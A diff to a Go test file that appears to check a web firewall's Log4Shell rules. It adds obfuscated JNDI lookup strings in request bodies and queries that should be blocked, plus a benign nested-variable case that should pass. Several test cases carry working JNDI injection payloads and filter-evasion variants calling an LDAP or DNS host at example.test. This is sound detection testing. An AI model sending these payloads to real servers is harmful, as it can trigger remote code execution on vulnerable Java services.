@@ -94,6 +94,8 @@ func TestADistributionRefusesKnownBadInputs(t *testing.T) {
 		"a query":                    {"GET", "/?q=" + jndi, "", nil, "Log4JRCE_QUERYSTRING"},
 		"a query with two encodings": {"GET", "/?q=" + strings.ReplaceAll(jndi, "%", "%25"), "", nil, "Log4JRCE_QUERYSTRING"},
 		"a hidden lookup":            {"GET", "/?q=%24%7B%24%7Blower:j%7Dndi:ldap:x%7D", "", nil, "Log4JRCE_QUERYSTRING"},
+		"a hidden letter":            {"POST", "/", "${jnd${x:-i}:ldap://example.test}", nil, "Log4JRCE_BODY"},
+		"two hidden letters":         {"POST", "/", "${j${k8s:k5:-ND}i:ldap://example.test}", nil, "Log4JRCE_BODY"},
 		"a header":                   {"GET", "/", "", []string{"X-Berth", "${jndi:dns://example.test}"}, "Log4JRCE_HEADER"},
 		"a body":                     {"POST", "/", "berth=${JNDI:ldap://example.test}", nil, "Log4JRCE_BODY"},
 		"a path":                     {"GET", "/" + jndi, "", nil, "Log4JRCE_URIPATH"},
@@ -116,6 +118,7 @@ func TestADistributionRefusesKnownBadInputs(t *testing.T) {
 	for name, target := range map[string]string{
 		"a template of a script":     "/?q=" + "%24%7Bberth%20%3F%20%24%7Bside%7D%20%3A%200%7D",
 		"a word":                     "/?q=jndi:ldap",
+		"a variable in a variable":   "/?q=" + "%24%7Bself:berths.%24%7Benv:SIDE%7D%7D",
 		"a page about Java":          "/java.lang.Runtime?q=getRuntime",
 		"a page with a similar name": "/web-information",
 	} {
